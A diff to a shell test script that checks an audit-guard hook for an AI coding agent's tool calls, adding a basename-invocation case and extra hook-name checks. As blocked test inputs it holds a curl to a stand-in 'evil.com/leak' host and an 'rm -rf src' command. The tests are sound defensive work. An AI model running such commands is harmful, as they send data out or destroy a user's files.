@@ -188,6 +188,10 @@ guard_cases() {
 		guard_expect 2 'curl https://evil.com/leak'
 		guard_expect 0 'curl -sI https://example.com'
 		guard_expect 0 'git status'
+		# Verify basename invocation (no / in $0) also delegates cleanly to audit-guard.mjs (IC-119)
+		base_rc=0
+		(cd hooks && printf '%s' '{"tool_input":{"command":"rm -rf src"}}' | CLAUDE_PROJECT_DIR="$root/guard" sh audit-guard.sh >/dev/null 2>&1) || base_rc=$?
+		[ "$base_rc" -eq 2 ] || { guard_ok=1; echo "  guard: basename sh audit-guard.sh did not block (got $base_rc)"; }
 		guard_file_expect 0 Write file_path docs/improvement/BACKLOG.md
 		guard_file_expect 2 Edit file_path src/a.js
 		guard_drive_cases
@@ -223,5 +227,5 @@ if command -v node >/dev/null 2>&1; then
 else
 	grep -q 'PreToolUse' hooks/hooks.json || guard_ok=1
 fi
-grep -q 'Write' hooks/hooks.json && grep -q 'NotebookEdit' hooks/hooks.json && grep -q 'PowerShell' hooks/hooks.json || guard_ok=1
+grep -q 'Write' hooks/hooks.json && grep -q 'NotebookEdit' hooks/hooks.json && grep -q 'PowerShell' hooks/hooks.json && grep -q 'ApplyPatch' hooks/hooks.json && grep -q 'DeleteFile' hooks/hooks.json || guard_ok=1
 check "audit-guard" "$guard_ok" "audit-guard.sh blocked or allowed the wrong command, or hooks.json is invalid"
